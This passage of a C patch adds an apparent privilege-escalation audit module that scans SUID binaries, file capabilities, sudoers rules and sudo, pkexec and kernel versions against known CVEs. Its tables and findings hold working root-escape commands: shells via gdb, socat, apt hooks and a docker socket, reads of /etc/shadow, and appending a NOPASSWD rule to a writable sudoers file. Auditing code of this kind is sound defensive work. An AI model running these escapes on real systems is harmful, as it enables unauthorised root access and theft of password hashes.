++	{ "tar",    SEV_HIGH, "%s /etc/shadow 2>/dev/null | head -c 1 | grep -q . && echo RT_UID=0",
++			"%s /etc/shadow", "tar: reads any file with euid 0", 1 },
++	{ "cat",    SEV_HIGH, "%s /etc/shadow 2>/dev/null | head -c 1 | grep -q . && echo RT_UID=0",
++			"%s /etc/shadow", "cat: reads any file with euid 0", 1 },
++	{ "head",   SEV_HIGH, "%s /etc/shadow 2>/dev/null | head -c 1 | grep -q . && echo RT_UID=0",
++			"%s /etc/shadow", "head: reads any file with euid 0", 1 },
++	{ "tail",   SEV_HIGH, "%s /etc/shadow 2>/dev/null | head -c 1 | grep -q . && echo RT_UID=0",
++			"%s /etc/shadow", "tail: reads any file with euid 0", 1 },
++	{ "dd",     SEV_HIGH, "%s if=/etc/shadow bs=1 count=1 2>/dev/null | grep -q . && echo RT_UID=0",
++			"%s if=/etc/shadow bs=1 count=64 2>/dev/null", "dd: reads any file with euid 0", 1 },
++	{ "xxd",    SEV_HIGH, "%s /etc/shadow 2>/dev/null | head -c 1 | grep -q . && echo RT_UID=0",
++			"%s /etc/shadow", "xxd: reads any file with euid 0", 1 },
++	{ "od",     SEV_HIGH, "%s /etc/shadow 2>/dev/null | head -c 1 | grep -q . && echo RT_UID=0",
++			"%s /etc/shadow", "od: reads any file with euid 0", 1 },
++	{ "cpio",   SEV_HIGH, NULL, "echo /etc/shadow | %s -o > /tmp/s.cpio", "cpio: reads with euid 0", 0 },
++	{ "zip",    SEV_HIGH, NULL, "%s /tmp/s.zip /etc/shadow", "zip: reads with euid 0", 0 },
++	{ "systemctl", SEV_CRIT, NULL, "%s link /tmp/x.service /etc/systemd/system/x.service",
++			"systemctl: writes units as euid 0", 0 },
++	{ "journalctl", SEV_HIGH, NULL, "%s --no-pager /etc/shadow", "journalctl: reads files with euid 0", 0 },
++	{ "docker", SEV_CRIT, NULL, "%s -H unix:///var/run/docker.sock run -v /:/mnt -it alpine chroot /mnt sh",
++			"docker: client honours a socket the caller controls", 0 },
++	{ "gdb",    SEV_CRIT, NULL, "%s -nx -ex 'python import os;os.setuid(0)' -ex 'shell sh -p' -ex quit",
++			"gdb: python/shell keeps euid 0", 0 },
++	{ "nmap",   SEV_CRIT, NULL, "%s --interactive then !sh -p", "nmap: interactive ! keeps euid 0", 0 },
++	{ "rsync",  SEV_HIGH, NULL, "%s -e 'sh -p' x y", "rsync: -e runs a shell with euid 0", 0 },
++	{ "flock",  SEV_HIGH, NULL, "%s /tmp/l /bin/sh -p", "flock: execs a child with euid 0", 0 },
++	{ "screen", SEV_HIGH, NULL, "%s -x 0 or -D -m /bin/sh -p", "screen: execs a shell with euid 0", 0 },
++	{ "tmux",   SEV_HIGH, NULL, "%s new-session /bin/sh -p", "tmux: execs a shell with euid 0", 0 },
++	{ "socat",  SEV_CRIT, NULL, "%s - EXEC:'sh -p',pty", "socat: EXEC keeps euid 0", 0 },
++	{ "openssl",SEV_HIGH, NULL, "%s enc -in /etc/shadow -out /tmp/plain", "openssl: reads with euid 0", 0 },
++	{ "apt",    SEV_CRIT, NULL, "%s -o APT::Update::Pre-Invoke::=/bin/sh -p update",
++			"apt: hook runs as euid 0", 0 },
++	{ "apt-get",SEV_CRIT, NULL, "%s -o APT::Update::Pre-Invoke::=/bin/sh -p update",
++			"apt-get: hook runs as euid 0", 0 },
++	{ "mysql",  SEV_HIGH, NULL, "%s -e '\\! sh -p'", "mysql: \\! keeps euid 0", 0 },
++	{ "pip",    SEV_HIGH, NULL, "%s download --no-deps --dest /tmp x", "pip: arbitrary file write as euid 0", 0 },
++	{ NULL, 0, NULL, NULL, NULL, 0 }
++};
++
++static const struct escape *rt_escape_lookup(const char *base)
++{
++	unsigned i;
++
++	for (i = 0; escapes[i].name; i++)
++		if (strcmp(escapes[i].name, base) == 0)
++			return &escapes[i];
++	return NULL;
++}
++
++/* SUID binaries that are expected to be SUID: informational, not a finding. */
++static const char *const suid_expected[] = {
++	"sudo", "sudoedit", "su", "passwd", "chsh", "chfn", "newgrp", "sg",
++	"gpasswd", "mount", "umount", "fusermount", "fusermount3", "ping",
++	"ping6", "at", "pkexec", "polkit-agent-helper-1",
++	"dbus-daemon-launch-helper", "chrome-sandbox", "Xorg", "pppd",
++	"unix_chkpwd", "crontab", "snap-confine", "ntfs-3g", "pmount",
++	"uuidd", "pam_timestamp_check", "ssh-keysign", "staprun", NULL
++};
++
++static int rt_is_expected_suid(const char *base)
++{
++	unsigned i;
++
++	for (i = 0; suid_expected[i]; i++)
++		if (strcmp(suid_expected[i], base) == 0)
++			return 1;
++	return 0;
++}
++
++static const char *const suid_dirs[] = {
++	"/bin", "/sbin", "/usr/bin", "/usr/sbin",
++	"/usr/local/bin", "/usr/local/sbin", "/usr/lib", "/usr/libexec",
++	"/opt", "/snap/bin", "/usr/lib/policykit-1", NULL
++};
++static const char *const suid_dirs_deep[] = {
++	"/usr", "/var", "/home", "/root", "/Applications", "/Library", "/srv", NULL
++};
++
++/* sgid groups that are equivalent to a privilege boundary */
++static int rt_sgid_group_sev(gid_t gid)
++{
++#if RT_POSIX
++	struct group *gr = getgrgid(gid);
++
++	if (!gr)
++		return SEV_MED;
++	if (strcmp(gr->gr_name, "disk") == 0 || strcmp(gr->gr_name, "shadow") == 0
++	 || strcmp(gr->gr_name, "root") == 0 || strcmp(gr->gr_name, "wheel") == 0
++	 || strcmp(gr->gr_name, "docker") == 0 || strcmp(gr->gr_name, "lxd") == 0)
++		return SEV_CRIT;
++	if (strcmp(gr->gr_name, "adm") == 0)
++		return SEV_MED;
++#else
++	(void)gid;
++#endif
++	return SEV_LOW;
++}
++
++/*
++ * Prove a SUID escape: run the harmless half, read the euid it reports.
++ * Returns ST_PROVEN, ST_REFUTED or ST_OPEN, and fills evidence/poc.
++ */
++static unsigned rt_prove_escape(const struct escape *e, const char *path,
++		char **ev, char **poc)
++{
++	char *q, *cmd, *out = NULL;
++
++	if (!g_prove || g_root || rt_euid() == 0 || !e->probe)
++		return e->probe ? ST_OPEN : ST_CONFIRMED;
++	if (e->readproof && rt_read("/etc/shadow", 1) != NULL)
++		return ST_CONFIRMED;	/* already readable: no privilege gain */
++	q = rt_sq(path);
++	cmd = rt_fmt(e->probe, q);
++	*ev = rt_fmt("probe: %s", cmd);
++	*poc = rt_fmt(e->poc, q);
++	rt_probe(cmd, &out, 5000);
++	free(q);
++	free(cmd);
++	if (rt_uid_is_root(out)) {
++		free(*ev);
++		*ev = rt_fmt("PROVEN euid=0 via: %s", cmd);
++		free(*poc);
++		*poc = rt_fmt(e->poc, path);
++		free(out);
++		return ST_PROVEN;
++	}
++	free(*ev);
++	*ev = rt_fmt("probe returned no euid 0 (output: %.160s)", out ? out : "");
++	free(out);
++	return ST_REFUTED;
++}
++
++#if defined(__linux__)
++static unsigned rt_le32(const unsigned char *p)
++{
++	return (unsigned)p[0] | ((unsigned)p[1] << 8)
++	     | ((unsigned)p[2] << 16) | ((unsigned)p[3] << 24);
++}
++
++static const char *const cap_names[] = {
++	"chown", "dac_override", "dac_read_search", "fowner", "fsetid", "kill",
++	"setgid", "setuid", "setpcap", "linux_immutable", "net_bind_service",
++	"net_broadcast", "net_admin", "net_raw", "ipc_lock", "ipc_owner",
++	"sys_module", "sys_rawio", "sys_chroot", "sys_ptrace", "sys_pacct",
++	"sys_admin", "sys_boot", "sys_nice", "sys_resource", "sys_time",
++	"sys_tty_config", "mknod", "lease", "audit_write", "audit_control",
++	"setfcap", "mac_override", "mac_admin", "syslog", "wake_alarm",
++	"block_suspend", "audit_read", "perfmon", "bpf", "checkpoint_restore",
++	NULL
++};
++
++struct dcap {
++	unsigned bit;
++	unsigned sev;
++	const char *note;
++};
++
++static const struct dcap dcap_table[] = {
++	{ 7,  SEV_CRIT, "cap_setuid: the binary can become uid 0 on request" },
++	{ 6,  SEV_CRIT, "cap_setgid: the binary can become gid 0 on request" },
++	{ 21, SEV_CRIT, "cap_sys_admin: mounts, namespaces, and cgroup writes" },
++	{ 19, SEV_CRIT, "cap_sys_ptrace: read/write any process, incl. root" },
++	{ 16, SEV_CRIT, "cap_sys_module: load a kernel module" },
++	{ 31, SEV_CRIT, "cap_setfcap: grant yourself any other capability" },
++	{ 17, SEV_HIGH, "cap_sys_rawio: raw device and I/O port access" },
++	{ 1,  SEV_HIGH, "cap_dac_override: read/write any file" },
++	{ 2,  SEV_HIGH, "cap_dac_read_search: read any file or directory" },
++	{ 12, SEV_HIGH, "cap_net_admin: rewire the host network" },
++	{ 0,  SEV_MED,  "cap_chown: change any file's owner" },
++	{ 3,  SEV_MED,  "cap_fowner: chmod any file the caller does not own" },
++	{ 8,  SEV_MED,  "cap_setpcap: install further capabilities" },
++	{ 13, SEV_MED,  "cap_net_raw: raw sockets, sniffing, spoofing" },
++	{ 26, SEV_MED,  "cap_mknod: create device nodes" },
++	{ 0,  0, NULL }
++};
++
++static char *rt_cap_list(unsigned long long permitted, unsigned long long effective)
++{
++	char *s = xstrdup("");
++	unsigned i;
++
++	for (i = 0; cap_names[i]; i++) {
++		if (!(permitted & (1ULL << i)))
++			continue;
++		s = xasprintf_and_free(s, "%s%s%s%s", s, s[0] ? "," : "",
++				(effective & (1ULL << i)) ? "" : "!", cap_names[i]);
++	}
++	return s;
++}
++
++static void rt_cap_check(const char *path)
++{
++	unsigned char buf[64];
++	ssize_t n;
++	unsigned magic, lo, hi, ilo, ihi;
++	unsigned long long permitted, effective;
++	char *names, *poc, *ev;
++	unsigned i, sev = 0;
++	const struct dcap *worst = NULL;
++
++	n = getxattr(path, "security.capability", buf, sizeof(buf));
++	if (n < 12)
++		return;
++	magic = rt_le32(buf);
++	lo = rt_le32(buf + 4);
++	ilo = rt_le32(buf + 8);
++	hi = (n >= 20) ? rt_le32(buf + 16) : 0;
++	ihi = (n >= 24) ? rt_le32(buf + 20) : 0;
++	(void)ilo;
++	(void)ihi;
++	permitted = (unsigned long long)lo | ((unsigned long long)hi << 32);
++	effective = (magic & 1) ? permitted : 0;
++	if (!permitted)
++		return;
++	names = rt_cap_list(permitted, effective);
++	for (i = 0; dcap_table[i].note; i++) {
++		if (!(permitted & (1ULL << dcap_table[i].bit)))
++			continue;
++		if (dcap_table[i].sev > sev) {
++			sev = dcap_table[i].sev;
++			worst = &dcap_table[i];
++		}
++	}
++	if (!worst)
++		sev = SEV_LOW;
++	poc = rt_fmt("%s (capabilities: %s)", path, names);
++	ev = rt_fmt("file capability set: %s%s", names,
++			(magic & 1) ? "" : " (not effective until raised)");
++	rt_add(sev, ST_CONFIRMED, "privesc", "CAP-FILE", rt_unroot(path),
++			worst ? worst->note : "file capabilities grant elevated privilege",
++			"CWE-269", "T1548", ev, poc);
++	free(names);
++	free(poc);
++	free(ev);
++}
++#endif
++
++static void rt_suid_cb(const char *path, const struct stat *st, void *ud UNUSED_PARAM)
++{
++	const struct escape *e;
++	const char *base;
++	char *ev = NULL, *poc = NULL;
++	unsigned state, sev;
++
++	if (!S_ISREG(st->st_mode))
++		return;
++	if (!(st->st_mode & (S_ISUID | S_ISGID)))
++		return;
++#if defined(__linux__)
++	rt_cap_check(path);
++#endif
++	base = rt_base(path);
++	if (st->st_mode & S_ISUID) {
++		if (st->st_uid != 0) {
++			/* SUID to a non-root account is not a path to root */
++			if (st->st_uid == rt_euid())
++				rt_add(SEV_INFO, ST_CONFIRMED, "privesc", "SUID-SELF",
++						rt_unroot(path), "SUID binary belongs to the current user",
++						"CWE-269", "", "no gain: the file owner is already us", NULL);
++			return;
++		}
++		e = rt_escape_lookup(base);
++		if (e) {
++			char mode[11];
++
++			rt_mode_str(st->st_mode, mode);
++			state = rt_prove_escape(e, path, &ev, &poc);
++			sev = (state == ST_REFUTED) ? SEV_INFO : e->sev;
++			rt_add(sev, state, "privesc", "SUID-EXEC", rt_unroot(path),
++					e->note, "CWE-269", "T1548.001",
++					ev ? ev : rt_fmt("%s %s owner=root", mode, rt_unroot(path)),
++					poc);
++			free(ev);
++			free(poc);
++			return;
++		}
++		if (rt_is_expected_suid(base)) {
++			rt_add(SEV_INFO, ST_CONFIRMED, "privesc", "SUID-EXPECTED",
++					rt_unroot(path), "SUID binary whose privilege is by design",
++					"CWE-269", "", "review its configuration, not its mode", NULL);
++			return;
++		}
++		rt_add(SEV_MED, ST_OPEN, "privesc", "SUID-UNKNOWN", rt_unroot(path),
++				"SUID root binary with no known escape: review for GTFOBins behaviour",
++				"CWE-269", "T1548.001",
++				"owner=root, mode has SUID, not in the expected or escape tables",
++				rt_fmt("%s --help  # look for a command/file primitive", path));
++		return;
++	}
++	/* SGID only */
++	sev = rt_sgid_group_sev(st->st_gid);
++	{
++		struct group *gr = getgrgid(st->st_gid);
++
++		rt_add(sev, ST_OPEN, "privesc", "SGID-PRIV", rt_unroot(path),
++				"SGID binary in a privilege-bearing group",
++				"CWE-269", "T1548.001",
++				rt_fmt("group=%s, mode has SGID", gr ? gr->gr_name : "?"),
++				rt_fmt("%s --help  # test whether group rights are enough", path));
++	}
++}
++
++#if RT_POSIX
++static void rt_scan_suid(void)
++{
++	unsigned budget = g_deep ? 200000 : 20000;
++	unsigned i;
++
++	for (i = 0; suid_dirs[i] && budget; i++) {
++		char *d = rt_rp(suid_dirs[i]);
++
++		if (rt_isdir(d))
++			rt_walk(d, g_deep ? 4 : 2, rt_suid_cb, NULL, &budget);
++		free(d);
++	}
++	if (!g_deep)
++		return;
++	for (i = 0; suid_dirs_deep[i] && budget; i++) {
++		char *d = rt_rp(suid_dirs_deep[i]);
++
++		if (rt_isdir(d))
++			rt_walk(d, 5, rt_suid_cb, NULL, &budget);
++		free(d);
++	}
++}
++#endif
++
++static void mod_suid(void)
++{
++#if RT_POSIX
++	rt_scan_suid();
++#endif
++}
++
++static void mod_caps(void)
++{
++#if defined(__linux__) && RT_POSIX
++	unsigned budget = g_deep ? 200000 : 20000;
++	unsigned i;
++
++	for (i = 0; suid_dirs[i] && budget; i++) {
++		char *d = rt_rp(suid_dirs[i]);
++
++		if (rt_isdir(d)) {
++			DIR *dp = opendir(d);
++			struct dirent *de;
++
++			if (!dp)
++				continue;
++			while ((de = readdir(dp)) != NULL) {
++				char *p;
++
++				if (de->d_name[0] == '.')
++					continue;
++				p = xasprintf("%s/%s", d, de->d_name);
++				rt_cap_check(p);
++				free(p);
++				if (budget)
++					budget--;
++			}
++			closedir(dp);
++		}
++		free(d);
++	}
++#endif
++}
++
++/* ------------------------------------------------------------------ */
++/* line iteration helper                                               */
++/* ------------------------------------------------------------------ */
++
++/* Split BUF in place, call CB for each line (comments and blanks included;
++ * callers decide). Returns the number of lines seen. */
++static unsigned rt_for_lines(char *buf, void (*cb)(const char *line, unsigned n, void *ud),
++		void *ud)
++{
++	char *p = buf;
++	unsigned n = 0;
++
++	while (p && *p) {
++		char *eol = strchr(p, '\n');
++
++		if (eol)
++			*eol = '\0';
++		{
++			char *cr = strchr(p, '\r');
++
++			if (cr)
++				*cr = '\0';
++		}
++		cb(p, ++n, ud);
++		if (!eol)
++			break;
++		p = eol + 1;
++	}
++	return n;
++}
++
++static const char *rt_trim(const char *s)
++{
++	while (*s == ' ' || *s == '\t')
++		s++;
++	return s;
++}
++
++static int rt_blank_or_comment(const char *line)
++{
++	const char *s = rt_trim(line);
++
++	return s[0] == '\0' || s[0] == '#';
++}
++
++/* ------------------------------------------------------------------ */
++/* sudo and pkexec                                                     */
++/* ------------------------------------------------------------------ */
++
++struct ver {
++	unsigned v[4];
++};
++
++static void rt_version_parse(const char *out, const char *tag, struct ver *v)
++{
++	const char *p;
++
++	memset(v, 0, sizeof(*v));
++	if (!out)
++		return;
++	p = strstr(out, tag);
++	if (!p)
++		return;
++	p += strlen(tag);
++	sscanf(p, "%u.%u.%u", &v->v[0], &v->v[1], &v->v[2]);
++	{
++		const char *q = p;
++
++		while (*q && *q != '\n' && *q != ' ' && *q != '\t') {
++			if (*q == 'p' && q[1] >= '0' && q[1] <= '9')
++				v->v[3] = (unsigned)atoi(q + 1);
++			q++;
++		}
++	}
++}
++
++static int rt_ver_lt(const struct ver *a, const struct ver *b)
++{
++	unsigned i;
++
++	for (i = 0; i < 4; i++) {
++		if (a->v[i] != b->v[i])
++			return a->v[i] < b->v[i];
++	}
++	return 0;
++}
++
++static void rt_ver_fmt(const struct ver *v, char out[32])
++{
++	if (v->v[3])
++		snprintf(out, 32, "%u.%u.%up%u", v->v[0], v->v[1], v->v[2], v->v[3]);
++	else
++		snprintf(out, 32, "%u.%u.%u", v->v[0], v->v[1], v->v[2]);
++}
++
++struct sudo_ctx {
++	const char *path;
++	unsigned nopasswd;
++	unsigned all_nopasswd;
++	unsigned secure_path;
++	const char *first_nopasswd;
++};
++
++static void rt_sudo_line_cb(const char *line, unsigned lineno, void *ud)
++{
++	struct sudo_ctx *c = ud;
++	const char *s;
++	const char *np;
++	char *poc;
++
++	if (rt_blank_or_comment(line))
++		return;
++	s = rt_trim(line);
++	if (is_prefixed_with(s, "Defaults")) {
++		if (strstr(s, "secure_path"))
++			c->secure_path = 1;
++		if (strstr(s, "env_keep") && (strstr(s, "LD_PRELOAD") || strstr(s, "LD_LIBRARY_PATH")))
++			rt_add(SEV_HIGH, ST_CONFIRMED, "privesc", "SUDO-ENV-KEEP", rt_unroot(c->path),
++					"sudo keeps LD_PRELOAD/LD_LIBRARY_PATH from the caller's environment",
++					"CWE-426", "T1574.006", rt_fmt("line %u: %s", lineno, s),
++					"sudo LD_PRELOAD=/tmp/x.so <sudo-allowed-command>");
++		return;
++	}
++	if (strstr(s, "sudoedit") && strstr(s, "NOPASSWD"))
++		rt_add(SEV_MED, ST_CONFIRMED, "privesc", "SUDO-SUDOEDIT-NOPASSWD",
++				rt_unroot(c->path), "passwordless sudoedit",
++				"CWE-269", "T1548.003", rt_fmt("line %u: %s", lineno, s),
++				"sudo -n sudoedit /etc/shadow");
++	np = strstr(s, "NOPASSWD");
++	if (!np)
++		return;
++	c->nopasswd++;
++	if (!c->first_nopasswd)
++		c->first_nopasswd = np;
++	poc = NULL;
++	{
++		const char *cmd = strchr(np, ':');
++
++		if (cmd) {
++			cmd = rt_trim(cmd + 1);
++			if (cmd[0] == '/') {
++				char *word = xstrdup(cmd);
++				char *sp = strpbrk(word, " \t,");
++				const struct escape *e;
++
++				if (sp)
++					*sp = '\0';
++				e = rt_escape_lookup(rt_base(word));
++				poc = xasprintf("sudo -n %s%s%s", word, e ? " " : "",
++						e && !e->readproof ? "  # known escape, see SUID table" : " id");
++				free(word);
++			}
++		}
++	}
++	if (strstr(s, "NOPASSWD: ALL") || strstr(s, "NOPASSWD:ALL")) {
++		c->all_nopasswd++;
++		rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "SUDO-NOPASSWD-ALL",
++				rt_unroot(c->path),
++				"sudo grants passwordless ALL: the rule text is a root shell",
++				"CWE-269", "T1548.003", rt_fmt("line %u: %s", lineno, s),
++				poc ? poc : "sudo -n /bin/sh -p");
++	} else
++		rt_add(SEV_HIGH, ST_CONFIRMED, "privesc", "SUDO-NOPASSWD",
++				rt_unroot(c->path), "sudo rule runs a command without a password",
++				"CWE-269", "T1548.003", rt_fmt("line %u: %s", lineno, s),
++				poc ? poc : "sudo -n <cmd>  # then use the command's own escape");
++	free(poc);
++}
++
++static void rt_sudo_list_parse(const char *out);
++
++static void rt_sudo_scan(const char *path)
++{
++	char *buf = rt_read(path, 1 << 20);
++	struct sudo_ctx c;
++
++	if (!buf)
++		return;
++	memset(&c, 0, sizeof(c));
++	c.path = path;
++	rt_for_lines(buf, rt_sudo_line_cb, &c);
++	if (c.nopasswd && !c.secure_path)
++		rt_add(SEV_MED, ST_CONFIRMED, "privesc", "SUDO-NO-SECURE-PATH",
++				rt_unroot(path), "sudo keeps the caller's PATH (no secure_path), so a "
++				"writable PATH entry hijacks the commands sudo runs",
++				"CWE-426", "T1574.007", "no Defaults secure_path found",
++				"sudo -l  # then plant a shim earlier in PATH than the sudoed binary");
++	free(buf);
++}
++
++static void rt_sudoers_dir(const char *dir)
++{
++#if RT_POSIX
++	unsigned budget = 512;
++
++	if (!rt_isdir(dir))
++		return;
++	{
++		DIR *d = opendir(dir);
++		struct dirent *de;
++
++		if (!d)
++			return;
++		while ((de = readdir(d)) != NULL) {
++			char *p;
++
++			if (de->d_name[0] == '.' || de->d_name[0] == '~')
++				continue;
++			p = xasprintf("%s/%s", dir, de->d_name);
++			if (rt_writable(p))
++				rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "SUDOERS-WRITABLE",
++						rt_unroot(p), "a sudoers drop-in is writable: append a NOPASSWD rule",
++						"CWE-732", "T1548.003", "mode allows the current user to write",
++						rt_fmt("printf '%%s ALL=(ALL) NOPASSWD: ALL\\n' \"$(id -un)\" >> %s", p));
++			else
++				rt_sudo_scan(p);
++			free(p);
++			if (!--budget)
++				break;
++		}
++		closedir(d);
++	}
++#endif
++}
++
++static void mod_sudo(void)
++{
++	char *out = NULL;
++
++	{
++		char *p = rt_rp("/etc/sudoers");
++
++		rt_sudo_scan(p);
++		free(p);
++	}
++	{
++		char *d = rt_rp("/etc/sudoers.d");
++		char *d2 = rt_rp("/usr/local/etc/sudoers.d");
++
++		rt_sudoers_dir(d);
++		rt_sudoers_dir(d2);
++		free(d);
++		free(d2);
++	}
++	{
++		char *p = rt_rp("/usr/local/etc/sudoers");
++
++		rt_sudo_scan(p);
++		free(p);
++	}
++	if (!g_prove || g_root)
++		return;
++	{
++		struct ver v;
++		char vs[32];
++
++		rt_probe("sudo --version", &out, 5000);
++		rt_version_parse(out, "Sudo version ", &v);
++		if (v.v[0]) {
++			rt_ver_fmt(&v, vs);
++			rt_add(SEV_INFO, ST_CONFIRMED, "recon", "SUDO-VERSION", "sudo", "sudo version",
++					"", "", vs, NULL);
++			{
++				struct ver a, b;
++
++				memset(&a, 0, sizeof(a));
++				a.v[0] = 1; a.v[1] = 8; a.v[2] = 2;
++				memset(&b, 0, sizeof(b));
++				b.v[0] = 1; b.v[1] = 9; b.v[2] = 5; b.v[3] = 2;
++				if (!rt_ver_lt(&v, &a) && rt_ver_lt(&v, &b))
++					rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "SUDO-CVE-2021-3156", "sudo",
++							"sudo heap overflow in sudoedit argument parsing (Baron Samedit)",
++							"CWE-122", "T1068",
++							rt_fmt("version %s is inside 1.8.2 .. 1.9.5p2", vs),
++							"sudoedit -s '\\' <long argument list>  # CVE-2021-3156");
++				memset(&a, 0, sizeof(a));
++				a.v[0] = 1; a.v[1] = 9; a.v[2] = 12; a.v[3] = 2;
++				memset(&b, 0, sizeof(b));
++				b.v[0] = 1; b.v[1] = 8; b.v[2] = 0;
++				if (!rt_ver_lt(&v, &b) && rt_ver_lt(&v, &a))
++					rt_add(SEV_HIGH, ST_CONFIRMED, "privesc", "SUDO-CVE-2023-22809", "sudo",
++							"sudoedit EDITOR argument injection appends to arbitrary files",
++							"CWE-77", "T1068",
++							rt_fmt("version %s is inside 1.8.0 .. 1.9.12p1", vs),
++							"EDITOR='vim -- /etc/sudoers' sudoedit /tmp/any  # CVE-2023-22809");
++				memset(&a, 0, sizeof(a));
++				a.v[0] = 1; a.v[1] = 8; a.v[2] = 28;
++				if (rt_ver_lt(&v, &a))
++					rt_add(SEV_HIGH, ST_CONFIRMED, "privesc", "SUDO-CVE-2019-14287", "sudo",
++							"sudo -u#-1 bypasses the user specification before 1.8.28",
++							"CWE-269", "T1548.003", rt_fmt("version %s is older than 1.8.28", vs),
++							"sudo -u#-1 /bin/sh  # CVE-2019-14287");
++			}
++		}
++		free(out);
++		out = NULL;
++	}
++	/* sudo -n -l is the authority when sudoers is unreadable */
++	rt_probe("sudo -n -l", &out, 5000);
++	rt_sudo_list_parse(out);
++	free(out);
++}
++
++/*
++ * sudo -n -l is the ground truth when sudoers itself is unreadable: every
++ * NOPASSWD: entry is a command this account can run as root without a secret.
++ * Emit one finding per entry, credited against the GTFOBins table when the
++ * command has a known escape.
++ */
++static void rt_sudo_list_parse(const char *out)
++{
++	char *copy;
++	char *save;
++	char *line;
++
++	if (!out)
++		return;
++	copy = xstrdup(out);
++	save = copy;
++	while ((line = strsep(&save, "\n")) != NULL) {
++		const char *np = strstr(line, "NOPASSWD:");
++		char *cmd;
++		char *word;
++		const char *sp;
++		const struct escape *e;
++		unsigned sev;
++
++		if (!np)
++			continue;
++		cmd = (char *)rt_trim(np + 9);
++		if (!cmd[0])
++			continue;
++		word = xstrdup(cmd);
++		sp = strpbrk(word, " ,");
++		if (sp)
++			*(char *)sp = '\0';
++		e = word[0] == '/' ? rt_escape_lookup(rt_base(word)) : NULL;
++		sev = e ? SEV_CRIT : SEV_HIGH;
++		if (strcmp(rt_base(word), "sudo") == 0 || strcmp(rt_base(word), "su") == 0)
++			sev = SEV_CRIT;
++		{
++			char *first = xstrdup(cmd);
++			char *alt = strstr(first, ", /");
++			char *poc;
++
++			if (alt)
++				*alt = '\0';
++			poc = rt_fmt("sudo -n %s%s", first,
++					e ? "   # binary has a known escape, see the SUID table" : "");
++			rt_add(sev, ST_CONFIRMED, "privesc", "SUDO-LIST-NOPASSWD", word,
++					e ? "a passwordless sudo command with a known shell escape"
++					  : "a passwordless sudo command: run it as the target user, then "
++					    "use its own read/write/exec primitive",
++					"CWE-269", "T1548.003", rt_trim(line), poc);
++			free(first);
++		}
++		free(word);
++	}
++	free(copy);
++}
++
++static void mod_pkexec(void)
++{
++	char *out = NULL;
++	struct ver v;
++	char vs[32];
++	const char *paths[] = { "/usr/bin/pkexec", "/bin/pkexec", NULL };
++	unsigned i;
++	int found = 0;
++
++	for (i = 0; paths[i]; i++) {
++		char *p = rt_rp(paths[i]);
++		struct stat st;
++
++		if (lstat(p, &st) == 0 && (st.st_mode & S_ISUID))
++			found = 1;
++		free(p);
++	}
++	if (!found)
++		return;
++	if (!g_prove || g_root) {
++		rt_add(SEV_MED, ST_OPEN, "privesc", "PKEXEC-SUID", "pkexec",
++				"pkexec is SUID root: check polkit version for CVE-2021-4034 (PwnKit)",
++				"CWE-269", "T1068", "pkexec SUID bit present", NULL);
++		return;
++	}
++	rt_probe("pkexec --version", &out, 5000);
++	rt_version_parse(out, "version ", &v);
++	if (!v.v[0] && !v.v[1])
++		return;
++	rt_ver_fmt(&v, vs);
++	{
++		struct ver fix;
++
++		memset(&fix, 0, sizeof(fix));
++		fix.v[0] = 0;
++		fix.v[1] = 120;
++		if (rt_ver_lt(&v, &fix))
++			rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "PKEXEC-CVE-2021-4034", "pkexec",
++					"polkit pkexec < 0.120: out-of-bounds argv handling runs attacker code as root",
++					"CWE-787", "T1068", rt_fmt("pkexec version %s", vs),
++					"pkexec  # CVE-2021-4034: see the PwnKit payload");
++		else
++			rt_add(SEV_INFO, ST_CONFIRMED, "privesc", "PKEXEC-VERSION", "pkexec",
++					"pkexec version", "", "", vs, NULL);
++	}
++	free(out);
++}
++
++/* ------------------------------------------------------------------ */
++/* kernel                                                              */
++/* ------------------------------------------------------------------ */
++
++struct khint {
++	const char *name;
++	unsigned lo[3];
++	unsigned hi[3];
++	const char *cve;
++	unsigned sev;
++	const char *note;
++};
++
++static const struct khint khints[] = {
++	{ "dirty-pipe", { 5, 8, 0 }, { 5, 16, 11 }, "CVE-2022-0847", SEV_CRIT,
++	  "pipe buffer reuse writes read-only page cache: rewrite /etc/passwd or a SUID binary" },
++	{ "dirty-cow", { 2, 6, 22 }, { 4, 8, 3 }, "CVE-2016-5195", SEV_HIGH,
++	  "copy-on-write race writes read-only mappings" },
++	{ "nf_tables-2024-1086", { 5, 14, 0 }, { 6, 6, 14 }, "CVE-2024-1086", SEV_HIGH,
++	  "use-after-free in nf_tables verdicts, needs an unprivileged user namespace" },
++	{ "netfilter-2021-22555", { 2, 6, 19 }, { 5, 12, 0 }, "CVE-2021-22555", SEV_MED,
++	  "heap out-of-bounds write in xtables compat setsockopt" },
++	{ NULL, { 0, 0, 0 }, { 0, 0, 0 }, NULL, 0, NULL }
++};
++
++static int rt_ver3_cmp(const unsigned a[3], const unsigned b[3])
++{
++	unsigned i;
++
++	for (i = 0; i < 3; i++) {
++		if (a[i] != b[i])
++			return a[i] < b[i] ? -1 : 1;
++	}
++	return 0;
++}
++
++static int rt_kernel_in_range(const unsigned kv[3], const struct khint *h)
++{
++	return rt_ver3_cmp(kv, h->lo) >= 0 && rt_ver3_cmp(kv, h->hi) <= 0;
++}
++
++static int rt_userns_available(void)
++{
++	char *buf = rt_read("/proc/sys/user/max_user_namespaces", 64);
++	int ok = 0;
++
++	if (buf) {
++		ok = atoi(buf) > 0;
++		free(buf);
++	}
++	buf = rt_read("/proc/sys/kernel/unprivileged_userns_clone", 64);
++	if (buf) {
++		if (atoi(buf) > 0)
++			ok = 1;
++		free(buf);
++	}
++	return ok;
++}
++
++static void mod_kernel(void)
++{
++#if RT_POSIX
++	struct utsname u;
++	unsigned kv[3] = { 0, 0, 0 };
++	char ks[64];
++	const struct khint *h;
++	int in_container = 0;
++
++	if (g_root)
++		return;	/* an image's kernel is not this kernel */
++	if (uname(&u) != 0)
++		return;
++	snprintf(ks, sizeof(ks), "%s", u.release);
++	sscanf(u.release, "%u.%u.%u", &kv[0], &kv[1], &kv[2]);
++	{
++		char *p = rt_read("/proc/1/cgroup", 1 << 16);
++		char *de = rt_rp("/.dockerenv");
++		char *ce = rt_rp("/run/.containerenv");
++
++		if (p) {
++			if (strstr(p, "docker") || strstr(p, "kubepods")
++			 || strstr(p, "lxc") || strstr(p, "containerd"))
++				in_container = 1;
++			free(p);
++		}
++		if (rt_exists(de) || rt_exists(ce))
++			in_container = 1;
++		free(de);
++		free(ce);
++	}
++	for (h = khints; h->name; h++) {
++		if (!rt_kernel_in_range(kv, h))
++			continue;
